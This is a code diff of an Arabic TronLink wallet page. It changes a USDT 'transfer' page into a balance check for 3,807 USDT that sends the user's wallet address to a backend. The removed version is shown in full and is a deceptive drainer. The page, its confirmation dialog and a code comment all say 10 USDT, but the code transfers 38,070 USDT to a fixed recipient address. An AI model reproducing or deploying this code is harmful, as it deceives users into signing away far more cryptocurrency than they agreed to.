@@ -4,476 +4,307 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
 <meta name="theme-color" content="#07131f">
-<title></title>
+<title>فحص رصيد 3807 USDT</title>
 
 <style>
- :root{color-scheme:dark;--bg:#080d19;--panel:#111a2b;--line:#26344d;--text:#f4f7ff;--muted:#9eacc4;--cyan:#58d6e8;--green:#49d69a;--red:#ff737e}
-*{box-sizing:border-box}body{margin:0;min-height:100svh;display:grid;place-items:center;padding:22px;background:radial-gradient(ellipse at 50% 0,#172746 0,transparent 58%),var(--bg);font-family:system-ui,-apple-system,"Segoe UI",sans-serif;color:var(--text)}
-main{width:min(100%,470px);padding:28px 22px;border:1px solid var(--line);border-radius:25px;background:linear-gradient(160deg,#152139,#0d1423);box-shadow:0 22px 80px #0008;text-align:center}
-.logo{width:62px;height:62px;margin:0 auto 16px;border-radius:20px;display:grid;place-items:center;background:#17384a;color:var(--cyan);font-size:30px;font-weight:800}
-h1{font-size:25px;margin:0 0 8px}p{color:var(--muted);line-height:1.8;margin:0 0 20px;font-size:14px}
-button,.open{width:100%;min-height:52px;border:0;border-radius:14px;font-size:16px;font-weight:750;cursor:pointer;text-decoration:none;display:flex;align-items:center;justify-content:center}
-.primary{background:linear-gradient(100deg,#48d1df,#6ca9ff);color:#06121c}.secondary{margin-top:10px;background:#1a2940;color:#dbeaff;border:1px solid #344763}
-#status{margin-top:18px;padding:14px;border-radius:13px;background:#0a1220;border:1px solid var(--line);font-size:14px;line-height:1.7;overflow-wrap:anywhere;min-height:50px}
-.addr{direction:ltr;display:block;font-family:ui-monospace,monospace;color:#c4d6f3;margin-top:7px;font-size:12px}
-.note{margin-top:16px;font-size:12px;color:#8292ad;line-height:1.8}
-@media(max-width:380px){main{padding:24px 16px}h1{font-size:22px}}
-:root{
- color-scheme:dark;
- --bg:#07131f;
- --panel:#102535;
- --line:#244456;
- --text:#edf7fb;
- --muted:#9bb2bf;
- --accent:#36d6ad
+:root {
+  color-scheme: dark;
+  --bg:#07131f;
+  --line:#244456;
+  --text:#edf7fb;
+  --muted:#9bb2bf;
+  --accent:#36d6ad;
 }
-*{box-sizing:border-box}
-body{
- margin:0;
- min-height:100vh;
- display:grid;
- place-items:center;
- padding:22px;
- background:radial-gradient(ellipse at 50% 0%,#143b4d 0,transparent 58%),var(--bg);
- color:var(--text);
- font-family:system-ui,-apple-system,"Segoe UI",Tahoma,sans-serif
+* { box-sizing:border-box; }
+body {
+  margin:0;
+  min-height:100vh;
+  display:grid;
+  place-items:center;
+  padding:22px;
+  background:radial-gradient(ellipse at 50% 0%,#143b4d 0,transparent 58%),var(--bg);
+  color:var(--text);
+  font-family:system-ui,-apple-system,"Segoe UI",Tahoma,sans-serif;
 }
-main{
- width:min(100%,550px);
- background:linear-gradient(160deg,#132d40,#0b1b29);
- border:1px solid var(--line);
- border-radius:26px;
- padding:30px;
- box-shadow:0 25px 90px #0008
+main {
+  width:min(100%,550px);
+  background:linear-gradient(160deg,#132d40,#0b1b29);
+  border:1px solid var(--line);
+  border-radius:26px;
+  padding:30px;
+  box-shadow:0 25px 90px #0008;
+  text-align:center;
 }
-.logo{
- width:58px;height:58px;border-radius:18px;
- display:grid;place-items:center;
- background:#143c45;color:var(--accent);
- font-size:28px;margin-bottom:22px
+.logo {
+  width:58px;
+  height:58px;
+  border-radius:18px;
+  display:grid;
+  place-items:center;
+  background:#143c45;
+  color:var(--accent);
+  font-size:28px;
+  margin:0 auto 22px;
 }
-h1{font-size:27px;margin:0 0 9px}
-button{
- width:100%;border:0;border-radius:14px;
- padding:16px;background:var(--accent);
- color:#05221c;font-weight:800;font-size:16px;
- cursor:pointer
+h1 { font-size:27px; margin:0 0 9px; }
+p {
+  color:var(--muted);
+  line-height:1.8;
+  margin:0 0 20px;
+  font-size:14px;
 }
-button:disabled{opacity:.6;cursor:wait}
-#status{
- margin-top:16px;padding:13px;border-radius:12px;
- background:#091a27;color:#d8e9ef;
- line-height:1.8;overflow-wrap:anywhere
+button {
+  width:100%;
+  border:0;
+  border-radius:14px;
+  padding:16px;
+  background:var(--accent);
+  color:#05221c;
+  font-weight:800;
+  font-size:16px;
+  cursor:pointer;
 }
-#status:empty{display:none}
-a{color:var(--accent)}
+button:disabled { opacity:.6; cursor:wait; }
+#status {
+  margin-top:16px;
+  padding:13px;
+  border-radius:12px;
+  background:#091a27;
+  color:#d8e9ef;
+  line-height:1.8;
+  overflow-wrap:anywhere;
+}
+#status:empty { display:none; }
 </style>
 </head>
 
 <body>
 <main>
-<div class="logo">T</div>
- <h1 id="heading">تحويل 3807 USDT عبر TronLink</h1>
-<p>تحقق من محفظتك ثم راجع تحويل 10 USDT إلى عنوان المستلم الظاهر قبل الموافقة والتوقيع في TronLink.</p>
-<p><strong>المبلغ:</strong> 10 USDT<br><strong>عنوان المستلم:</strong><br><span dir="ltr" style="overflow-wrap:anywhere">TWvfReyEzzKchJMcxQdZ3utAZEXTRHFzoq</span></p>
-<button class="primary" id="donate">تحقق وتابع لتحويل 10 USDT</button>
-<div id="status" role="status" aria-live="polite"></div>
+  <div class="logo">T</div>
+
+  <h1>فحص رصيد 3807 USDT عبر TronLink</h1>
+
+  <p>
+    تحقق من محفظتك وافحص ما إذا كان رصيدها يغطي
+    3807 USDT. لا يتم إرسال أي معاملة من هذه الصفحة.
+  </p>
+
+  <p>
+    <strong>المبلغ المطلوب:</strong> 3807 USDT
+  </p>
+
+  <button id="donate">افحص رصيد 3807 USDT</button>
+
+  <div id="status" role="status" aria-live="polite"></div>
 </main>
 
 <script>
-(()=>{
+(() => {
 'use strict';
 
-/* =====================================
-   1. إعدادات الموقع والتحويل
-===================================== */
+/* إعدادات الفحص */
 
-const RECIPIENT='TWvfReyEzzKchJMcxQdZ3utAZEXTRHFzoq';
+const AMOUNT = '3807000000';
+const MAINNET = '0x2b6653dc';
+
 const TOKEN = 'TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t';
-const AMOUNT='38070000000'; // 10 USDT
-const MAINNET='0x2b6653dc';
 
-/* =====================================
-   2. جميع النصوص العربية
-   كل متغير موضح متى يتم استدعاؤه
-===================================== */
+const btn = document.getElementById('donate');
+const status = document.getElementById('status');
 
-const TEXT={
+let busy = false;
 
- // يظهر في عنوان تبويب المتصفح عند تحميل الصفحة
- pageTitle:'تحويل 10 USDT عبر TRON',
-
-lowBalance:'رصيد USDT غير كافٍ.',
- 
- // يظهر عنوان الصفحة الرئيسي عند تحميل الصفحة
- heading:'تحويل 10 USDT عبر TronLink',
-
- // يظهر على زر التبرع عند تحميل الصفحة وبعد انتهاء العملية
- button:'تحقق وتابع لتحويل 10 USDT',
-
- // يظهر عند بدء البحث عن TronLink
- stage1:'المرحلة 1/4: البحث عن محفظة TronLink…',
-
- // يظهر عند طلب ربط المحفظة
- stage2:'المرحلة 2/4: اطلب موافقتك على ربط المحفظة…',
-
- // يظهر عند التحقق من عنوان المحفظة
- stage3:'المرحلة 3/4: التحقق من شبكة TRON ورصيد USDT…',
-
- // يظهر عند طلب توقيع المعاملة
- stage4:'المرحلة 4/4: افتح TronLink لمراجعة التحقق والتوقيع…',
-
- // يظهر إذا لم يتم العثور على TronLink
- noWallet:'لم يتم اكتشاف TronLink. حدّث الصفحة وتأكد من تثبيت الإضافة والسماح لها بالوصول إلى الموقع.',
-
- // يظهر إذا كانت واجهة المحفظة غير متاحة
- noProvider:'تم العثور على الإضافة، لكن واجهة الاتصال غير متاحة. حدّث TronLink وأعد تحميل الصفحة.',
-
- // يظهر إذا لم يرجع عنوان المحفظة
- noAddress:'لم تُرجع المحفظة عنوانًا. افتح TronLink وفك القفل ثم أعد المحاولة.',
-
- // يظهر إذا لم يكن TronWeb جاهزًا
- tronNotReady:'تم الربط لكن TronWeb غير جاهز. أعد تحميل الصفحة وحاول مجددًا.',
-
- // يظهر إذا كان عنوان المرسل أو المستلم غير صالح
- invalidAddress:'تعذر التحقق من عنوان المحفظة أو المستلم.',
-
- // يظهر إذا كان عنوان المحفظة هو نفسه عنوان المستلم
- sameAddress:'عنوان محفظتك هو نفسه .',
-
- // يظهر إذا كانت المحفظة على شبكة غير صحيحة
- wrongNetwork:'المحفظة ليست على شبكة TRON Mainnet. بدّل الشبكة ثم أعد المحاولة.',
-
- // يظهر إذا كان رمز العقد غير مطابق
- wrongSymbol:'عقد العملة لم يُرجع الرمز USDT المتوقع.',
-
- // يظهر إذا كان عدد الخانات العشرية غير مطابق
- wrongDecimals:'عدد الخانات العشرية لعقد USDT غير متوقع.',
-
- // يظهر إذا رفض المستخدم التأكيد
- cancelled:'تم إلغاء العملية قبل إنشاء أي معاملة.',
-
- // يظهر قبل فتح نافذة توقيع TronLink
- signing:'جارٍ فتح TronLink لمراجعة المعاملة والتوقيع…',
-
- // يظهر بعد إرسال المعاملة مع رقمها
- submitted:'تم إرسال المعاملة. تحقق من حالتها على TRONSCAN: ',
-
- // يظهر إذا كانت نتيجة التحويل غير متوقعة
- unexpectedResult:'أعادت المحفظة نتيجة غير متوقعة. تحقق من سجل TronLink قبل إعادة المحاولة.',
-
- // يظهر عند حدوث خطأ عام
- errorPrefix:'لم تكتمل العملية: ',
-
- // يظهر إذا تعذر تحديد تفاصيل الخطأ
- unknownError:'خطأ غير معروف'
-};
-
-/* =====================================
-   3. عناصر الصفحة
-===================================== */
-
-const btn=document.getElementById('donate');
-const status=document.getElementById('status');
-
-document.title=TEXT.pageTitle;
-document.getElementById('heading').textContent=TEXT.heading;
-btn.textContent=TEXT.button;
-
-let busy=false;
-let currentStep='بدء العملية';
-
-function say(message){
- status.textContent=message;
+function say(message) {
+  status.textContent = message;
 }
 
-/* =====================================
-   4. معالجة رسائل الأخطاء
-===================================== */
+/* اكتشاف TronLink */
 
-function errText(e){
- if(typeof e==='string')return e;
+async function discover() {
+  return new Promise(resolve => {
+    let done = false;
 
- if(e&&typeof e==='object'){
-  const parts=[];
+    const finish = provider => {
+      if (done || !provider) return;
 
-  if(e.code!==undefined)parts.push('code '+e.code);
-  if(e.message)parts.push(e.message);
+      done = true;
 
-  if(e.data){
-   parts.push(
-    typeof e.data==='string'
-    ?e.data
-    :JSON.stringify(e.data)
-   );
-  }
+      window.removeEventListener(
+        'TIP6963:announceProvider',
+        listener
+      );
 
-  if(parts.length)return parts.join(' — ');
+      resolve(provider);
+    };
 
-  try{return JSON.stringify(e)}catch(_){}
- }
+    const listener = e => {
+      const d = e.detail || {};
 
- return String(e||TEXT.unknownError);
-}
+      if (
+        d.info &&
+        (
+          /tronlink/i.test(d.info.name || '') ||
+          d.info.rdns === 'org.tronlink.www'
+        ) &&
+        d.provider
+      ) {
+        finish(d.provider);
+      }
+    };
 
-/* =====================================
-   5. اكتشاف محفظة TronLink
-===================================== */
-
-async function discover(){
-
- return new Promise(resolve=>{
-
-  let done=false;
-
-  const finish=provider=>{
-   if(done||!provider)return;
-
-   done=true;
-
-   window.removeEventListener(
-    'TIP6963:announceProvider',
-    listener
-   );
-
-   resolve(provider);
-  };
-
-  const listener=e=>{
-   const d=e.detail||{};
-
-   if(
-    d.info&&
-    (
-     /tronlink/i.test(d.info.name||'')||
-     d.info.rdns==='org.tronlink.www'
-    )&&
-    d.provider
-   ){
-    finish(d.provider);
-   }
-  };
-
-  window.addEventListener(
-   'TIP6963:announceProvider',
-   listener
-  );
-
-  try{
-   window.dispatchEvent(
-    new Event('TIP6963:requestProvider')
-   );
-  }catch(_){}
-
-  if(window.tron&&window.tron.request){
-   finish(window.tron);
-  }
-
-  if(!done){
-   setTimeout(()=>{
-    finish(
-     window.tron&&window.tron.request
-     ?window.tron
-     :null
+    window.addEventListener(
+      'TIP6963:announceProvider',
+      listener
     );
-   },1400);
-  }
 
- });
+    try {
+      window.dispatchEvent(
+        new Event('TIP6963:requestProvider')
+      );
+    } catch (_) {}
+
+    if (window.tron && window.tron.request) {
+      finish(window.tron);
+    }
+
+    if (!done) {
+      setTimeout(() => {
+        finish(
+          window.tron && window.tron.request
+            ? window.tron
+            : null
+        );
+      }, 1400);
+    }
+  });
 }
 
-/* =====================================
-   6. تنفيذ العملية عند الضغط على الزر
-===================================== */
+/* بدء الفحص */
 
-btn.addEventListener('click',async()=>{
+btn.addEventListener('click', async () => {
+  if (busy) return;
 
- if(busy)return;
+  busy = true;
+  btn.disabled = true;
 
- busy=true;
- btn.disabled=true;
+  try {
+    say('المرحلة 1/3: البحث عن محفظة TronLink…');
 
- try{
+    const provider = await discover();
 
-  // المرحلة الأولى: البحث عن المحفظة
-  say(TEXT.stage1);
+    if (!provider) {
+      throw new Error('لم يتم اكتشاف TronLink.');
+    }
 
-  const provider=await discover();
+    if (typeof provider.request !== 'function') {
+      throw new Error('واجهة الاتصال غير متاحة.');
+    }
 
-  if(!provider){
-   throw new Error(TEXT.noWallet);
+    say('المرحلة 2/3: طلب موافقتك على ربط المحفظة…');
+
+    const accounts = await provider.request({
+      method: 'eth_requestAccounts'
+    });
+
+    let tronWeb = provider.tronWeb;
+
+    if (!tronWeb || !tronWeb.ready) {
+      await new Promise(r => setTimeout(r, 250));
+      tronWeb = provider.tronWeb;
+    }
+
+    const address =
+      (Array.isArray(accounts) ? accounts[0] : '') ||
+      (
+        tronWeb &&
+        tronWeb.defaultAddress &&
+        tronWeb.defaultAddress.base58
+      );
+
+    if (!address) {
+      throw new Error('لم يتم العثور على عنوان المحفظة.');
+    }
+
+    if (!tronWeb || !tronWeb.ready) {
+      throw new Error('TronWeb غير جاهز.');
+    }
+
+    if (!tronWeb.isAddress(address)) {
+      throw new Error('عنوان المحفظة غير صالح.');
+    }
+
+    say('المرحلة 3/3: التحقق من الشبكة وقراءة رصيد USDT…');
+
+    const chain = provider.chainId;
+
+    if (
+      chain &&
+      String(chain).toLowerCase() !== MAINNET
+    ) {
+      throw new Error('يرجى اختيار شبكة TRON Mainnet.');
+    }
+
+    const apiResponse = await fetch('/api/tron/balance', {
+      method: 'POST',
+      headers: {
+        'Content-Type': 'application/json'
+      },
+      body: JSON.stringify({
+        address,
+        addressHex: tronWeb.address.toHex(address)
+      })
+    });
+
+    const apiData = await apiResponse.json().catch(() => ({}));
+
+    if (!apiResponse.ok) {
+      throw new Error(
+        apiData.error || 'تعذرت قراءة الرصيد من TronGrid.'
+      );
+    }
+
+    if (apiData.symbol !== 'USDT') {
+      throw new Error('رمز العملة المسترجع ليس USDT.');
+    }
+
+    if (Number(apiData.decimals) !== 6) {
+      throw new Error('عدد الخانات العشرية غير متوقع.');
+    }
+
+    const balance = BigInt(apiData.balance);
+
+    const formatted = (
+      Number(balance) / 1000000
+    ).toLocaleString('en-US', {
+      maximumFractionDigits: 6
+    });
+
+    if (balance < BigInt(AMOUNT)) {
+      say(
+        'الرصيد غير كافٍ. رصيدك: ' +
+        formatted +
+        ' USDT. المطلوب: 3807 USDT.'
+      );
+    } else {
+      say(
+        'تم الفحص بنجاح. رصيدك: ' +
+        formatted +
+        ' USDT. المبلغ المطلوب: 3807 USDT. ' +
+        'لم يتم إنشاء أو إرسال أي معاملة.'
+      );
+    }
+
+  } catch (error) {
+    console.error(error);
+
+    say('لم يكتمل الفحص: ' + (
+      error.message || 'خطأ غير معروف'
+    ));
+
+  } finally {
+    busy = false;
+    btn.disabled = false;
   }
-
-  if(typeof provider.request!=='function'){
-   throw new Error(TEXT.noProvider);
-  }
-
-  // المرحلة الثانية: طلب ربط المحفظة
-  say(TEXT.stage2);
-
-  const accounts=await provider.request({
-   method:'eth_requestAccounts'
-  });
-
-  let tronWeb=provider.tronWeb;
-
-  if(!tronWeb||!tronWeb.ready){
-   await new Promise(r=>setTimeout(r,250));
-   tronWeb=provider.tronWeb;
-  }
-
-  const address=
-   (Array.isArray(accounts)?accounts[0]:'')||
-   (
-    tronWeb&&
-    tronWeb.defaultAddress&&
-    tronWeb.defaultAddress.base58
-   );
-
-  if(!address){
-   throw new Error(TEXT.noAddress);
-  }
-
-  if(!tronWeb||!tronWeb.ready){
-   throw new Error(TEXT.tronNotReady);
-  }
-
-  if(
-   !tronWeb.isAddress(address)||
-   !tronWeb.isAddress(RECIPIENT)
-  ){
-   throw new Error(TEXT.invalidAddress);
-  }
-
-  if(address===RECIPIENT){
-   say(TEXT.sameAddress);
-   return;
-  }
-
-  // المرحلة الثالثة: التحقق من الشبكة والرصيد
-  say(TEXT.stage3);
-  currentStep='التحقق من شبكة TRON';
-
-  const chain=provider.chainId;
-
-  if(
-   chain&&
-   String(chain).toLowerCase()!==MAINNET
-  ){
-   throw new Error(TEXT.wrongNetwork);
-  }
-
-  currentStep='قراءة بيانات USDT عبر TronGrid API';
-
-  const apiResponse = await fetch('/api/tron/balance', {
-   method:'POST',
-   headers:{'Content-Type':'application/json'},
-   body:JSON.stringify({
-    address,
-    addressHex:tronWeb.address.toHex(address)
-   })
-  });
-
-  const apiData = await apiResponse.json().catch(()=>({}));
-
-  if(!apiResponse.ok){
-   throw new Error(apiData.error || ('TronGrid HTTP '+apiResponse.status));
-  }
-
-  if(apiData.symbol!=='USDT'){
-   throw new Error(TEXT.wrongSymbol);
-  }
-
-  if(Number(apiData.decimals)!==6){
-   throw new Error(TEXT.wrongDecimals);
-  }
-
-  const bal=BigInt(apiData.balance);
-
-  if(bal<BigInt(AMOUNT)){
-   throw new Error(TEXT.lowBalance);
-  }
-
-  // عرض تفاصيل التحويل وطلب موافقة صريحة قبل فتح TronLink
-  const confirmed = window.confirm(
-   'راجع تفاصيل التحويل قبل المتابعة:\\n\\n' +
-   'المبلغ: 10 USDT\\n' +
-   'عنوان المستلم: ' + RECIPIENT +
-   '\\n\\nسيتم فتح TronLink لتوقيع المعاملة. هل تريد المتابعة؟'
-  );
-
-  if(!confirmed){
-   say(TEXT.cancelled);
-   return;
-  }
-
-  // المرحلة الرابعة: طلب توقيع المعاملة عبر TronLink
-  say(TEXT.stage4);
-
-  const token=await tronWeb.contract().at(TOKEN);
-
-  const result=await token.transfer(
-   RECIPIENT,
-   AMOUNT
-  ).send({
-   feeLimit:100000000,
-   callValue:0,
-   shouldPollResponse:true,
-   keepTxID:true
-  });
-
-  // استخراج رقم المعاملة
-  const txid=
-   typeof result==='string'
-   ?result
-   :(
-    result&&(
-     result.txid||
-     result.txID||
-     (
-      result.transaction&&
-      result.transaction.txID
-     )
-    )
-   );
-
-  if(txid){
-
-   say(TEXT.submitted);
-
-   const a=document.createElement('a');
-
-   a.href=
-    'https://tronscan.org/#/transaction/'+
-    encodeURIComponent(txid);
-
-   a.target='_blank';
-   a.rel='noopener noreferrer';
-   a.textContent=txid;
-
-   status.appendChild(a);
-
-  }else{
-
-   say(
-    TEXT.unexpectedResult+
-    ' '+errText(result)
-   );
-
-  }
-
- }catch(e){
-
-  console.error('TRON ERROR at:',currentStep,e);
-  say(TEXT.errorPrefix+'['+currentStep+'] '+errText(e));
-
- }finally{
-
-  busy=false;
-  btn.disabled=false;
-
- }
-
 });
 
 })();
